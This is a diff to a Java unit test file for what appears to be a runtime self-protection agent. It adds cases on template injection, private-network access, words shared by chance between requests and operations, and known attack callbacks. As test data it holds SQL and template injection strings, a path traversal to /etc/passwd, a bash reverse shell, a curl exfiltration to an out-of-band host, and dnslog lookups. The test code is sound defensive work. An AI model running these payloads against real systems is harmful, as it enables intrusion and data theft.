@@ -13,10 +13,13 @@ import static io.ohmyrasp.agent.core.Seen.load;
 import static io.ohmyrasp.agent.core.Seen.loadLibrary;
 import static io.ohmyrasp.agent.core.Seen.query;
 import static io.ohmyrasp.agent.core.Seen.read;
+import static io.ohmyrasp.agent.core.Seen.redirect;
+import static io.ohmyrasp.agent.core.Seen.resolve;
 import static io.ohmyrasp.agent.core.Seen.serve;
 import static io.ohmyrasp.agent.core.Seen.sql;
 import static io.ohmyrasp.agent.core.Seen.start;
 import static io.ohmyrasp.agent.core.Seen.startWith;
+import static io.ohmyrasp.agent.core.Seen.template;
 import static io.ohmyrasp.agent.core.Seen.write;
 import static io.ohmyrasp.agent.core.Seen.writeUnserved;
 import static org.junit.jupiter.api.Assertions.assertEquals;
@@ -280,6 +283,7 @@ class JudgeTest {
       sql("SELECT * FROM users WHERE name = 'x' OR '1'='1'").sends("form name", "x' OR '1'='1").isBlocked(Choice.QUERY_GRAMMAR);
       sql("SELECT * FROM users WHERE id = 1 UNION SELECT password FROM admin").sends("query id", "1 UNION SELECT password FROM admin")
           .isBlocked(Choice.QUERY_GRAMMAR);
+      sql("SELECT * FROM users WHERE id = 1 or 1").sends("query id", "1 or 1").isBlocked(Choice.QUERY_GRAMMAR);
       sql("SELECT * FROM users WHERE id = 1 AND sleep(5)").sends("query id", "1 AND sleep(5)").isBlocked(Choice.QUERY_GRAMMAR);
       sql("SELECT * FROM users WHERE name = 'admin'-- ' AND password = 'x'").sends("form user", "admin'-- ").isBlocked(Choice.QUERY_GRAMMAR);
       sql("SELECT * FROM t ORDER BY (CASE WHEN 1=1 THEN id ELSE name END)").sends("query sort", "(CASE WHEN 1=1 THEN id ELSE name END)")
@@ -342,6 +346,16 @@ class JudgeTest {
       evaluate("user.address[0].city").sends("form user.address[0].city", "x").sends("name", "user.address[0].city").isAllowed();
       evaluate("age >= 18 && city == 'Paris (France)'").sends("query filter", "age >= 18 && city == 'Paris (France)'").isAllowed();
       evaluate("hasRole('admin') && #id == 7").sends("query id", "7").isAllowed();
+    }
+
+    @Test
+    void theRequestMayAddTextToATemplateButNoCode() {
+      template("<p title='$!{user.name}'>Dear reader, it costs $5 (or #1)</p>").sends("form text", "it costs $5 (or #1)").isAllowed();
+      template("<div class=\"note\"><a onclick=\"open('x')\">more</a></div> $title").sends("form page", "<div class=\"note\"><a onclick=\"open('x')\">more</a></div>").isAllowed();
+      template("<input value='#set($x=\"\")$x.getClass()'>").sends("query q", "#set($x=\"\")$x.getClass()").isBlocked(Choice.WRITE_CODE);
+      template("Hello ${''.getClass().forName('java.lang.Runtime')}").sends("query name", "${''.getClass().forName('java.lang.Runtime')}").isBlocked(Choice.WRITE_CODE);
+      template("$user.name ordered $order.total").sends("form template", "$user.name ordered $order.total").isAllowed();
+      template("$mail.send($user)").sends("form template", "$mail.send($user)").byUser().isRecorded(Choice.WRITE_CODE);
     }
 
     @Test
@@ -490,7 +504,9 @@ class JudgeTest {
     @Test
     void aStrangerMayNotReachIntoThePrivateNetwork() {
       connect("http://10.1.2.3:8080/internal").sends("query url", "http://10.1.2.3:8080/internal").isBlocked(Choice.CONNECT_PRIVATE);
-      connect("http://intranet.example/", "192.168.0.9").sends("query url", "http://intranet.example/").isBlocked(Choice.CONNECT_PRIVATE);
+      redirect("http://evil.example/", "10.1.2.3").sends("query url", "http://evil.example/").isBlocked(Choice.CONNECT_PRIVATE);
+      // The place where the whole company logs in has a name that everybody may send.
+      connect("https://login.corp.example/token", "192.168.0.9").sends("query iss", "https://login.corp.example").isRecorded(Choice.CONNECT_PRIVATE);
       connect("http://10.1.2.3:8080/job/build").sends("form webhook", "http://10.1.2.3:8080/job/build").fromNearby().isAllowed();
       connect("http://10.1.2.3:8080/job/build").sends("form webhook", "http://10.1.2.3:8080/job/build").byUser().isRecorded(Choice.CONNECT_PRIVATE);
       connect("http://127.0.0.1:8080/admin").sends("query url", "http://127.0.0.1:8080/admin").fromNearby().isBlocked(Choice.CONNECT_INSIDE);
@@ -501,6 +517,68 @@ class JudgeTest {
       connect("https://example.org/logo.png").sends("query image", "https://example.org/logo.png").isAllowed();
       connect("http://127.0.0.1:9200/orders/_search").sends("query index", "orders").writes("http://127.0.0.1:9200/").isAllowed();
       connect("http://user-service/api/1", "10.2.3.4").sends("query app", "user-service").isAllowed();
+      resolve("127.0.0.1").sends("header x-forwarded-for", "127.0.0.1").isAllowed();
+    }
+  }
+
+  /** Requests are full of words, numbers and names that the program uses too. That does not make them the author of its operations. */
+  @Nested
+  @DisplayName("Words that a request and an operation share by chance")
+  class Coincidences {
+
+    @Test
+    void doNotChooseAProgram() {
+      start("/opt/java/bin/java", "-jar", "tool.jar").sends("query lang", "java").isAllowed();
+      start("/opt/java/bin/java", "-jar", "tool.jar").sends("query place", "opt").isAllowed();
+      start("convert", "in.png", "out.gif").sends("query action", "convert").isAllowed();
+      start("sh", "-c", "convert in.png out.gif").sends("query action", "convert").isAllowed();
+      start("/opt/tools/pdf-converter", "in.doc").sends("query tool", "pdf-converter").isAllowed();
+      startWith("LD_LIBRARY_PATH=/opt/db/libs", "/opt/db/bin/mysqld").sends("query kind", "db").isAllowed();
+      loadLibrary("/tmp/jansi-2.4/libjansi.so").sends("query place", "tmp").isAllowed();
+      // A request that brings the arguments too did choose it.
+      start("id", "-a").sends("query cmd", "id -a").isBlocked(Choice.START_PROGRAM);
+      start("sh", "-c", "id -a").sends("query cmd", "id -a").isBlocked(Choice.RUN_SCRIPT);
+      start("/tmp/x/bin/java", "-version").sends("form home", "/tmp/x").isBlocked(Choice.START_PROGRAM);
+    }
+
+    @Test
+    void doNotChooseAPlaceToConnectTo() {
+      connect("http://10.0.0.5:9200/_search").sends("query page", "10").isAllowed();
+      connect("http://localhost:9200/_search").sends("query redirect_uri", "http://localhost:3000/back").isAllowed();
+      load("ldap://ldap:389/ou=people").sends("query source", "ldap").isAllowed();
+      // Every client names the server it talks to, and a proxy puts there how it reaches this server.
+      connect("http://127.0.0.1:9200/_search").sends("header host", "127.0.0.1:8080").isAllowed();
+      connect("http://127.0.0.1:8080/status").sends("header host", "127.0.0.1:8080").isAllowed();
+      connect("http://169.254.169.254/latest").sends("header host", "169.254.169.254").isBlocked(Choice.CONNECT_INSIDE);
+      connect("tcp://127.0.0.1:9200").sends("header host", "127.0.0.1:9200").sends("form host", "127.0.0.1").isBlocked(Choice.CONNECT_INSIDE);
+      connect("http://localhost:9200/_shutdown").sends("query url", "localhost:9200/_shutdown").isBlocked(Choice.CONNECT_INSIDE);
+    }
+
+    @Test
+    void doNotChooseAFile() {
+      read("/proc/meminfo").sends("path", "/proc").isAllowed();
+      read("/home/app/.m2/apache-maven/boot").sends("query path", "/home/app/.m2/apache-maven/boot").isAllowed();
+      write("/data/projects/shop/META-INF/MANIFEST.MF").sends("form directory", "/data/projects/shop").isAllowed();
+      write("/opt/app/data/sys/db.opt").sends("query path", "/opt/app/data/sys/db.opt").isAllowed();
+      write("/srv/webapps/shop/pages/home.jsp").sends("path", "/shop/publish.jsp").isRecorded(Choice.WRITE_RUNNABLE);
+      write("/srv/webapps/shop/evil.jsp").sends("path", "/shop/evil.jsp/").isBlocked(Choice.WRITE_RUNNABLE);
+      read("/srv/app/files/x/../../../../../etc/passwd").sends("query name", "x/../../../../../etc/passwd").isBlocked(Choice.READ_ELSEWHERE);
+      read("etc/config.xml").sends("query name", "etc/config.xml").isAllowed();
+    }
+
+    @Test
+    void doNotSetAnOption() {
+      database("jdbc:mysql://db/shop?allowLoadLocalInfile=true").sends("query active", "true").isAllowed();
+      database("jdbc:mysql://db/shop?allowLoadLocalInfile=true").sends("form options", "allowLoadLocalInfile=true").isBlocked(Choice.CHANGE_SETTINGS);
+      include("file:/work/app/conf/tld.xml", "jar:file:/work/lib/x.jar!/y.xml").sends("query q", "work").isAllowed();
+    }
+
+    @Test
+    void doNotChangeAQuery() {
+      sql("select u.name_full from users u order by u.name_full").sends("query sort", "u.name").isAllowed();
+      sql("/* insert for Game */insert into game (title) values (?)").sends("query do", "insert").isAllowed();
+      sql("/* insert for Game */insert into game (title) values (?)").sends("path", "/insert").byStranger().isAllowed();
+      sql("/* from 7 */ delete from t /* */ select 1").sends("query user", "7 */ delete from t /*").isBlocked(Choice.QUERY_GRAMMAR);
     }
   }
 
@@ -525,6 +603,7 @@ class JudgeTest {
     void isRefusedWhoeverWroteIt() {
       start("sh", "-c", "bash -i >& /dev/tcp/10.0.0.1/9 0>&1").isBlocked(Choice.KNOWN_ATTACK);
       start("nslookup", "abc123.dnslog.cn").isBlocked(Choice.KNOWN_ATTACK);
+      resolve("abc123.dnslog.cn").isBlocked(Choice.KNOWN_ATTACK);
       start("sh", "-c", "curl http://x7.oastify.com/$(whoami)").isBlocked(Choice.KNOWN_ATTACK);
       connect("http://abc123.dnslog.cn/").isBlocked(Choice.KNOWN_ATTACK);
       load("ldap://c1.oast.fun/a").isBlocked(Choice.KNOWN_ATTACK);
